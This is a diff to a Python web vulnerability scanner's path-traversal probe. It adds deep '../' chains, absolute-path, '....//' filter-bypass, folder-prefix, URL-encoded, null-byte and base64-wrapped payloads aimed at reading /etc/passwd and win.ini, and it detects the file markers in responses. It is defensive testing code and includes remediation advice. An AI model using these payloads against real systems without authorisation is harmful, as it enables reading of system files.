@@ -20,9 +20,15 @@ world-readable markers (``etc/passwd`` and ``windows/win.ini``).
 
 1. the original value (baseline, and the control: a marker it already
    contains does not count);
-2. ``../`` chains of depth 2 to 6, plain and URL-encoded, with and without a
-   ``%00`` + original extension suffix, towards the two marker files. The
-   first response that carries a marker absent from the baseline is the proof.
+2. towards the two marker files: one ``../`` chain deep enough for any real
+   directory (``TRAVERSAL_DEPTH``), plain and URL-encoded, with and without a
+   ``%00`` + original extension suffix; the absolute path (a ``..`` filter in
+   front of a path join that takes an absolute name); ``....//`` (a filter
+   that removes ``../`` once); and the chain behind the original value's own
+   folder (a check that the name starts with it). A value that is itself the
+   base64 of a file name gets every payload in the same wrapping. The first
+   response that carries a marker absent from the baseline, as sent or inside
+   base64 content (a JSON download API), is the proof.
 
 ``cors`` (exactly ``CORS_MAX_REQUESTS``): one GET without ``Origin`` (the
 baseline), one with a fresh ``https://<random>.example`` origin and one with
@@ -35,6 +41,7 @@ attribute is reported as ``vulnerable: null``.
 
 from __future__ import annotations
 
+import base64
 import html
 import posixpath
 import re
@@ -111,7 +118,10 @@ _STRIPPED = re.compile(r"[\t\n\r]")
 TRAVERSAL_PROBE = "path_traversal"
 TRAVERSAL_CLASS = "file_handling"
 TRAVERSAL_CWE = "CWE-22"
-TRAVERSAL_MAX_REQUESTS = 10  # baseline + the nine payloads below
+TRAVERSAL_MAX_REQUESTS = 12  # baseline + the eleven payloads below
+# Levels climbed by every chain. Extra ``../`` stop at the root, so one deep chain reads what
+# any shallower one would; release-style deployments sit 8 to 10 levels down.
+TRAVERSAL_DEPTH = 12
 TRAVERSAL_REMEDIATION = (
     "Do not build a file path from request data. Map the value to a file through a server-side "
     "allow-list or an opaque id; if a name must be accepted, reject separators and '..', "
@@ -123,23 +133,34 @@ MARKER_FILES: dict[str, tuple[str, re.Pattern[str]]] = {
     "passwd": ("etc/passwd", re.compile(r"root:.*:0:0:")),
     "win_ini": ("windows/win.ini", re.compile(re.escape("[fonts]"))),
 }
-# ``(file, depth, encoding, null byte + original extension)``, in the order sent.
+# ``(file, form, null byte + original extension)``, in the order sent.
 # "plain" climbs with ``../``; "encoded" with ``%2e%2e%2f`` (on the wire for a
-# path segment; in the decoded value elsewhere, which catches a second decode).
-TRAVERSAL_PAYLOADS: tuple[tuple[str, int, str, bool], ...] = (
-    ("passwd", 2, "plain", False),
-    ("passwd", 4, "plain", False),
-    ("passwd", 6, "plain", False),
-    ("passwd", 6, "encoded", False),
-    ("passwd", 6, "plain", True),
-    ("passwd", 6, "encoded", True),
-    ("win_ini", 6, "plain", False),
-    ("win_ini", 6, "encoded", False),
-    ("win_ini", 6, "plain", True),
+# path segment; in the decoded value elsewhere, which catches a second decode);
+# "absolute" names the file from the root, with no ``..`` at all; "nested" climbs
+# with ``....//``, which is ``../`` once a filter has removed ``../`` from it;
+# "prefix" keeps the folder of the original value in front of the plain chain.
+TRAVERSAL_PAYLOADS: tuple[tuple[str, str, bool], ...] = (
+    ("passwd", "plain", False),
+    ("passwd", "absolute", False),
+    ("passwd", "nested", False),
+    ("passwd", "prefix", False),
+    ("passwd", "encoded", False),
+    ("passwd", "plain", True),
+    ("passwd", "encoded", True),
+    ("win_ini", "plain", False),
+    ("win_ini", "absolute", False),
+    ("win_ini", "encoded", False),
+    ("win_ini", "plain", True),
 )
 TRAVERSAL_CONTROL = (
-    "baseline: the original value; a marker that is already in the baseline response is not counted"
+    "baseline: the original value; a marker that is already in the baseline response (as sent "
+    "or inside base64 content) is not counted"
 )
+# A decoded file name: nothing but name characters, with an extension or a folder.
+_FILE_NAME = re.compile(r"(?=.*[./])[\w./\\ -]+", re.ASCII)
+_BASE64_VALUE = re.compile(r"[A-Za-z0-9+/_-]{4,}")
+_BASE64_RUN = re.compile(r"[A-Za-z0-9+/_-]{16,}")
+_URLSAFE = str.maketrans("+/", "-_")
 
 # ── CORS ─────────────────────────────────────────────────────────────
 
@@ -460,16 +481,60 @@ def _extension(value: str) -> str:
     return f".{extension}" if dot and stem and extension.isalnum() and len(extension) <= 6 else ""
 
 
-def traversal_payload(file: str, depth: int, encoding: str, extension: str, *, wire: bool) -> str:
+def traversal_payload(file: str, form: str, extension: str, *, wire: bool, folder: str = "") -> str:
     """One traversal value. ``wire``: written as it goes into a URL path (``%00`` is a NUL)."""
-    climb = "../" if encoding == "plain" else "%2e%2e%2f"
     path = MARKER_FILES[file][0]
-    if encoding == "encoded":
-        path = path.replace("/", "%2f")
+    if form == "absolute":
+        value = ("C:/" if file == "win_ini" else "/") + path
+    elif form == "encoded":
+        value = "%2e%2e%2f" * TRAVERSAL_DEPTH + path.replace("/", "%2f")
+    elif form == "nested":
+        value = "....//" * TRAVERSAL_DEPTH + path
+    else:
+        value = (folder if form == "prefix" else "") + "../" * TRAVERSAL_DEPTH + path
     suffix = ""
     if extension:
         suffix = ("%00" if wire else "\x00") + extension
-    return climb * depth + path + suffix
+    return value + suffix
+
+
+def _base64_name(value: str) -> tuple[str, bool, bool] | None:
+    """``(file name, url-safe alphabet, padded)`` when the value is a file name in base64."""
+    stripped = value.rstrip("=")
+    if not _BASE64_VALUE.fullmatch(stripped):
+        return None
+    try:
+        name = base64.urlsafe_b64decode(
+            stripped.translate(_URLSAFE) + "=" * (-len(stripped) % 4)
+        ).decode("ascii")
+    except ValueError:
+        return None
+    if not _FILE_NAME.fullmatch(name):
+        return None
+    return name, "-" in value or "_" in value, value.endswith("=") or len(stripped) % 4 == 0
+
+
+def _wrapped(payload: str, urlsafe: bool, padded: bool) -> str:
+    encode = base64.urlsafe_b64encode if urlsafe else base64.b64encode
+    value = encode(payload.encode("latin-1")).decode("ascii")
+    return value if padded else value.rstrip("=")
+
+
+def _marker(regex: re.Pattern[str], body: str) -> tuple[str, bool] | None:
+    """``(marker text, found inside base64)``: the body as sent, then each base64 run decoded."""
+    match = regex.search(body)
+    if match:
+        return match.group(0), False
+    for run in _BASE64_RUN.findall(body.replace("\\/", "/")):  # JSON may escape the slash
+        run = run[: len(run) - (len(run) % 4 == 1)].translate(_URLSAFE)
+        try:
+            decoded = base64.urlsafe_b64decode(run + "=" * (-len(run) % 4)).decode("latin-1")
+        except ValueError:
+            continue
+        match = regex.search(decoded)
+        if match:
+            return match.group(0), True
+    return None
 
 
 def path_traversal(ctx: Context, params: dict[str, Any]) -> ProbeResult:
@@ -499,13 +564,20 @@ def _examine_traversal(run: _MiscRun) -> ProbeResult:
         )
     body = text(baseline)
     in_baseline = sorted(
-        name for name, (_path, regex) in MARKER_FILES.items() if regex.search(body)
+        name for name, (_path, regex) in MARKER_FILES.items() if _marker(regex, body)
     )
-    extension = _extension(str(target.value))
+    wrapping = _base64_name(str(target.value))
+    name = wrapping[0] if wrapping else str(target.value)
+    wire = wire and not wrapping
+    extension = _extension(name)
+    # The folder a "starts with" check would insist on. A URL's is not a folder on the server.
+    folder = "" if "://" in name else name[: name.rfind("/") + 1]
     run.info["baseline"] = {"status": baseline.status, "markers_present": in_baseline}
     run.info["extension"] = extension or None
     run.info["encoding"] = (
-        "payloads are written as they go on the wire (path segment)"
+        "the original value is a file name in base64; every payload is sent in the same wrapping"
+        if wrapping
+        else "payloads are written as they go on the wire (path segment)"
         if wire
         else "payloads are the decoded value; the request encodes them once"
     )
@@ -513,17 +585,22 @@ def _examine_traversal(run: _MiscRun) -> ProbeResult:
     run.info["tried"] = tried
     skipped: list[str] = []
 
-    for file, depth, encoding, null_byte in TRAVERSAL_PAYLOADS:
-        role = f"{file}_d{depth}_{encoding}" + ("_null" if null_byte else "")
+    for file, form, null_byte in TRAVERSAL_PAYLOADS:
+        role = f"{file}_{form}" + ("_null" if null_byte else "")
         if null_byte and not extension:
             skipped.append(f"{role}: the original value has no extension to keep")
+            continue
+        if form == "prefix" and not folder:
+            skipped.append(f"{role}: the original value has no folder to keep")
             continue
         if file in in_baseline:
             skipped.append(f"{role}: the baseline already contains the {file} marker")
             continue
         payload = traversal_payload(
-            file, depth, encoding, extension if null_byte else "", wire=wire
+            file, form, extension if null_byte else "", wire=wire, folder=folder
         )
+        if wrapping:
+            payload = _wrapped(payload, wrapping[1], wrapping[2])
         capture = run.send(role, payload, f"read {MARKER_FILES[file][0]} ({role})")
         entry: dict[str, Any] = {
             "role": role,
@@ -535,18 +612,25 @@ def _examine_traversal(run: _MiscRun) -> ProbeResult:
             entry["marker"] = None
             run.unresolved.append(f"the {role} request got no answer ({_outcome(capture)})")
             continue
-        match = MARKER_FILES[file][1].search(text(capture))
+        match = _marker(MARKER_FILES[file][1], text(capture))
         entry["marker"] = bool(match)
         if match:
-            run.technique = f"{encoding}{'_null_byte' if null_byte else ''}"
+            run.technique = f"{form}{'_null_byte' if null_byte else ''}"
+            depth = 0 if form == "absolute" else TRAVERSAL_DEPTH
             run.info.update({"file": MARKER_FILES[file][0], "depth": depth})
+            run.info["marker_in_base64"] = match[1]
             if skipped:
                 run.info["skipped"] = skipped
+            how = (
+                "its absolute path"
+                if form == "absolute"
+                else f"{depth} levels of ../ ({form} form) to {MARKER_FILES[file][0]}"
+            )
             return run.result(
                 True,
-                f"{parameter!r} reads files outside its directory: {depth} levels of "
-                f"{encoding} ../ to {MARKER_FILES[file][0]} returned its contents "
-                f"(HTTP {capture.status}, marker {match.group(0)[:40]!r}), which the baseline "
+                f"{parameter!r} reads files outside its directory: {how} returned its contents "
+                f"(HTTP {capture.status}, marker {match[0][:40]!r}"
+                f"{', inside base64 content' if match[1] else ''}), which the baseline "
                 "response does not contain",
             )
     if skipped:
